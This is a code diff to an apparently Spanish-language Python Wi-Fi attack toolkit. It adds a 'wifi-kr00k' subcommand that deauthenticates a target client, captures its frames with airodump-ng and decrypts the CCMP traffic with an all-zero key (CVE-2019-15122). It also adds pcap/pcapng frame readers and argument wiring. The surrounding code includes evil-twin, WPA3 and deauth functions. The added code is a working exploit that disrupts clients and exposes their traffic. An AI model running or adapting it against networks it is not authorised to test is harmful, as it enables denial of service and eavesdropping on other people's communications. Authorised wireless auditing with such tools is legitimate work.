@@ -19,6 +19,7 @@ import tempfile
 import time
 
 from oui_lookup import posible_wpsplinter, vendor_de_mac
+from ccmp import ccmp_descifrar
 from wps_capture_utils import estado_wps, etiqueta_modelo, lista_wps, parse_wash_json
 
 
@@ -1600,6 +1601,96 @@ def _restaurar_si_monitor(interfaz):
         (t('wifi.restaurar_si_monitor.missing_interface', 'la interfaz {value} no existe; si hay monitor activo desactiva antes ({detail}mon) o responde otra interfaz', value=interfaz, detail=interfaz)))
 
 
+def kr00k(interfaz, bssid, canal, cliente=None, segundos=60, inyector=None,
+          captura=None, seco=False):
+    """Kr00k (CVE-2019-15122): tras una desasociación, un dispositivo
+    vulnerable re-cifra sus tramas con la TK ALL-CERO. Se desautentica al
+    cliente (si hay --inyector), se capturan N segundos de tramas suyas y se
+    prueba a descifrar cada CCMP con clave cero validando el MIC. No hay hash
+    offline: el veredicto es por dispositivo (fuga de keystream). Con
+    --captura se analiza un pcap existente sin tocar el aire."""
+    if cliente and not MAC.fullmatch(cliente.upper()):
+        raise ValueError((t('wifi.kr00k.invalid_client', '--cliente debe ser una MAC tipo AA:BB:CC:DD:EE:FF')))
+    if not 10 <= segundos <= 600:
+        raise ValueError((t('wifi.kr00k.invalid_duration', '--segundos debe estar entre 10 y 600')))
+    if captura is None:
+        interfaz = interfaz or ""
+        bssid = validar_objetivo(interfaz, bssid, canal)
+    else:
+        bssid = bssid.upper()
+        if not MAC.fullmatch(bssid):
+            raise ValueError((t('wifi.validar_objetivo.invalid_bssid', 'BSSID inválido')))
+    cliente = cliente.upper() if cliente else None
+    if seco:
+        if captura:
+            print(('Plan: ' + t('wifi.kr00k.plan_offline', 'probar clave CCMP cero en {value} (tramas de {detail})', value=captura, detail=cliente or bssid)))
+        else:
+            print(('Plan: ' + t('wifi.kr00k.plan', 'deauth a {detail} desde {extra} + {value}s de captura en {interf} y prueba de clave CCMP cero', value=segundos, detail=cliente or bssid, extra=inyector or interfaz, interf=interfaz)))
+        return 0
+    if captura:
+        pcap = Path(captura)
+        if not pcap.is_file():
+            raise ValueError((t('wifi.kr00k.missing_capture', 'no existe la captura {value}', value=captura)))
+        return _kr00k_informar(_kr00k_analizar(pcap, cliente), pcap)
+    if os.geteuid() != 0:
+        raise ValueError((t('wifi.kr00k.monitor_required', 'requiere sudo e interfaz en modo monitor (o usa --captura)')))
+    airodump = binario("airodump-ng")
+    os.umask(0o077)
+    carpeta = _carpeta_capturas("kr00k_")
+    try:
+        if inyector:
+            deauth(inyector, bssid, cliente, golpes=5, canal=canal)
+        cap = carpeta / "kr00k"
+        with open(os.devnull, "wb") as nada:
+            proc = subprocess.Popen(
+                [airodump, "--bssid", bssid, "-c", str(canal), "-w", str(cap),
+                 interfaz], stdout=nada, stderr=nada,
+                preexec_fn=limitar_captura)
+            try:
+                proc.wait(timeout=segundos)
+            except subprocess.TimeoutExpired:
+                proc.terminate()
+                proc.wait(timeout=15)
+        pcap = Path(str(cap) + "-01.cap")
+        if not pcap.is_file():
+            print((t('wifi.kr00k.empty_capture', 'captura Kr00k vacía: el AP no está en ese canal o no emite')))
+            return 3
+        return _kr00k_informar(_kr00k_analizar(pcap, cliente), pcap)
+    finally:
+        _ceder(carpeta)
+
+
+def _kr00k_analizar(pcap, cliente=None):
+    """(probadas, {mac_origen: tramas_con_clave_cero_valida})."""
+    vulnerables = {}
+    probadas = 0
+    for trama in tramas_crudas(pcap):
+        if trama[0] & 0x0C != 0x08 or not trama[1] & 0x40:
+            continue                                   # datos protegidos
+        origen = ":".join(f"{b:02X}" for b in trama[10:16])
+        if cliente and origen != cliente:
+            continue
+        ok, _ = ccmp_descifrar(trama, bytes(16))
+        probadas += 1
+        if ok:
+            vulnerables[origen] = vulnerables.get(origen, 0) + 1
+    return probadas, vulnerables
+
+
+def _kr00k_informar(resultado, pcap):
+    probadas, vulnerables = resultado
+    if vulnerables:
+        detalle = ", ".join(f"{m} ({n})" for m, n in sorted(
+            vulnerables.items()))
+        print((t('wifi.kr00k.vulnerable', 'Kr00k VULNERABLE: tramas descifradas con clave CCMP cero (MIC OK) de: {value}; captura: {detail}', value=detalle, detail=pcap)))
+        return 0
+    if probadas:
+        print((t('wifi.kr00k.no_detectado', 'Kr00k no detectado: {value} tramas protegidas probadas, ninguna descifra con clave cero (dispositivos sin la fuga o clave ya conocida)', value=probadas)))
+        return 1
+    print((t('wifi.kr00k.sin_tramas', 'sin tramas de datos protegidas del objetivo en la captura; prueba con más segundos o con --cliente')))
+    return 3
+
+
 def evil_twin(interfaz, ssid, canal=1, segundos=60, seco=False, clave=None):
     """Clon (abierto o WPA2-PSK con --clave) del SSID con hostapd+dnsmasq;
     cuenta qué clientes se asocian. Con clave el clon anuncia el mismo
@@ -2014,10 +2105,8 @@ def _ies_80211(cuerpo):
         i += 2 + largo
 
 
-def _endpoint_trama(frame, linktype):
-    """(prioridad, essid, bssid, canal) o None. prioridad: 1 beacon/probe
-    response (SSID+BSSID+canal), 2 probe/assoc request (SSID+BSSID),
-    3 frame de datos (sólo BSSID en addr3)."""
+def _desempaqueta_trama(frame, linktype):
+    """802.11 puro a partir del payload del enlace, o None si es corto."""
     if linktype == 127 and len(frame) > 4:          # radiotap
         import struct
         frame = frame[struct.unpack_from("<H", frame, 2)[0]:]
@@ -2026,7 +2115,15 @@ def _endpoint_trama(frame, linktype):
         frame = frame[struct.unpack_from("<I", frame, 4)[0]:]
     elif linktype == 0:                             # ethernet
         frame = frame[14:]
-    if len(frame) < 24:
+    return frame if len(frame) >= 24 else None
+
+
+def _endpoint_trama(frame, linktype):
+    """(prioridad, essid, bssid, canal) o None. prioridad: 1 beacon/probe
+    response (SSID+BSSID+canal), 2 probe/assoc request (SSID+BSSID),
+    3 frame de datos (sólo BSSID en addr3)."""
+    frame = _desempaqueta_trama(frame, linktype)
+    if frame is None:
         return None
     fc = frame[0]
     if fc in (0x80, 0x50) and len(frame) >= 36:     # beacon / probe response
@@ -2118,6 +2215,71 @@ def _leer_tramas_pcapng(fh):
             r = _endpoint_trama(cuerpo[20:20 + caplen], linktype)
             if r:
                 yield r
+
+
+def _tramas_crudas_pcap(fh):
+    import struct
+    cab = fh.read(24)
+    if len(cab) < 24:
+        return
+    magic = cab[:4]
+    if magic in (b"\xd4\xc3\xb2\xa1", b"\x4d\x3c\xb2\xa1"):
+        endian = "<"
+    elif magic in (b"\xa1\xb2\xc3\xd4", b"\xa1\xb2\x3c\x4d"):
+        endian = ">"
+    else:
+        return
+    linktype = struct.unpack_from(endian + "I", cab, 20)[0]
+    while True:
+        rec = fh.read(16)
+        if len(rec) < 16:
+            return
+        caplen = struct.unpack(endian + "IIII", rec)[2]
+        frame = fh.read(min(caplen, 65535))
+        if len(frame) < caplen:
+            fh.seek(caplen - len(frame), 1)
+        t = _desempaqueta_trama(frame, linktype)
+        if t:
+            yield t
+
+
+def _tramas_crudas_pcapng(fh):
+    import struct
+    fh.seek(0)
+    linktype = None
+    while True:
+        cab = fh.read(8)
+        if len(cab) < 8:
+            return
+        tipo, total = struct.unpack("<II", cab)
+        if total < 16:
+            return
+        cuerpo = fh.read(total - 12)
+        fh.read(4)
+        if tipo == 0x0A0D0D0A and len(cuerpo) >= 16:
+            if struct.unpack_from("<I", cuerpo, 0)[0] != 0x1A2B3C4D:
+                return
+        if tipo == 0x00000001 and len(cuerpo) >= 2:
+            linktype = struct.unpack_from("<H", cuerpo, 0)[0]
+        elif tipo == 0x00000003 and linktype is not None and cuerpo:
+            t = _desempaqueta_trama(cuerpo, linktype)
+            if t:
+                yield t
+        elif tipo == 0x00000006 and linktype is not None and len(cuerpo) >= 20:
+            caplen = struct.unpack_from("<I", cuerpo, 12)[0]
+            t = _desempaqueta_trama(cuerpo[20:20 + caplen], linktype)
+            if t:
+                yield t
+
+
+def tramas_crudas(ruta):
+    """Tramas 802.11 en crudo de un pcap/pcapng (API pública: wifi-kr00k)."""
+    with open(ruta, "rb") as fh:
+        cab = fh.read(4)
+        fh.seek(0)
+        lector = (_tramas_crudas_pcapng(fh) if cab == b"\x0a\x0d\x0d\x0a"
+                  else _tramas_crudas_pcap(fh))
+        yield from lector
 
 
 def _endpoint_pcap(ruta):
@@ -2324,6 +2486,15 @@ def main():
     wpa3_parser.add_argument("--canal", type=int, required=True)
     wpa3_parser.add_argument("--segundos", type=int, default=60)
     wpa3_parser.add_argument("--dry-run", action="store_true")
+    kr00k_parser = sub.add_parser("wifi-kr00k")
+    kr00k_parser.add_argument("--interfaz")
+    kr00k_parser.add_argument("--bssid", required=True)
+    kr00k_parser.add_argument("--canal", type=int, default=1)
+    kr00k_parser.add_argument("--cliente")
+    kr00k_parser.add_argument("--segundos", type=int, default=60)
+    kr00k_parser.add_argument("--inyector")
+    kr00k_parser.add_argument("--captura")
+    kr00k_parser.add_argument("--dry-run", action="store_true")
     twin_parser = sub.add_parser("wifi-evil-twin")
     twin_parser.add_argument("--interfaz", required=True)
     twin_parser.add_argument("--ssid", required=True)
@@ -2414,6 +2585,11 @@ def main():
         if args.accion == "wifi-wpa3":
             return wpa3(args.interfaz, args.bssid, args.canal, args.segundos,
                         args.dry_run)
+        if args.accion == "wifi-kr00k":
+            return kr00k(args.interfaz, args.bssid, args.canal,
+                         cliente=args.cliente, segundos=args.segundos,
+                         inyector=args.inyector, captura=args.captura,
+                         seco=args.dry_run)
         if args.accion == "wifi-evil-twin":
             return evil_twin(args.interfaz, args.ssid, args.canal, args.segundos,
                              args.dry_run, clave=args.clave)
